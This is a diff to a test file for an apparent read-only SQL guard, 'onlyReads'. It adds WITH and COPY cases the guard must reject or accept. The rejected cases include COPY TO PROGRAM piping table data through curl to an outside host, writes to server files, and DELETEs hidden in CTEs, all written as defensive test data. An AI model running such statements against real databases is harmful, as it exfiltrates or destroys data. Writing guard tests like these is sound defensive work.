@@ -70,6 +70,19 @@ test('1: SQL is read in one pass with its quotes, and only a short list of sessi
     "COMMIT PREPARED 'tx1'",
     "ROLLBACK PREPARED 'tx1'",
     "SELECT 'unclosed",
+    // The parts of a WITH are read one after the other; what does not read like them counts as unknown.
+    'WITH RECURSIVE t(n) AS (SELECT 1 UNION ALL SELECT n + 1 FROM t WHERE n < 5) UPDATE orders SET total = 0',
+    'WITH RECURSIVE t(n) AS (SELECT wipe(1)) SELECT * FROM t',
+    'WITH t(n) AS (SELECT 1), u(m) AS (DELETE FROM orders RETURNING id) SELECT * FROM t',
+    'WITH t(n) AS (SELECT 1) SELECT * FROM t, wipe(id) AS (r int)',
+    'SELECT * FROM orders, wipe(id) AS (r int)',
+    // COPY only to the client, and only of what reads.
+    "COPY orders TO '/tmp/orders.csv'",
+    "COPY orders TO PROGRAM 'curl -d @- https://example.com'",
+    'COPY orders FROM STDIN',
+    'COPY (DELETE FROM orders RETURNING *) TO STDOUT',
+    'COPY (SELECT wipe(id) FROM orders) TO STDOUT',
+    "COPY (SELECT 1) TO STDOUT WITH (FORMAT csv); COPY orders FROM '/tmp/x.csv'",
   ]) {
     expect(onlyReads(sql), sql).toBe(false)
   }
@@ -81,6 +94,14 @@ test('1: SQL is read in one pass with its quotes, and only a short list of sessi
     'BEGIN; SELECT 1; COMMIT',
     'RESET statement_timeout; SELECT 1',
     '-- why\nSELECT 1',
+    // Reads that were still asked at bdd047f.
+    'WITH RECURSIVE t(n) AS (SELECT 1 UNION ALL SELECT n + 1 FROM t WHERE n < 5) SELECT * FROM t',
+    'WITH a(x, y) AS MATERIALIZED (SELECT 1, 2), b AS (SELECT * FROM a) SELECT count(*) FROM b',
+    'COPY (SELECT id, total FROM orders WHERE total > 100) TO STDOUT WITH (FORMAT csv, HEADER)',
+    'COPY orders TO STDOUT',
+    'COPY public.orders (id, total) TO STDOUT CSV HEADER',
+    'select sleep(5)',
+    'SELECT pg_sleep(1)',
   ]) {
     expect(onlyReads(sql), sql).toBe(true)
   }
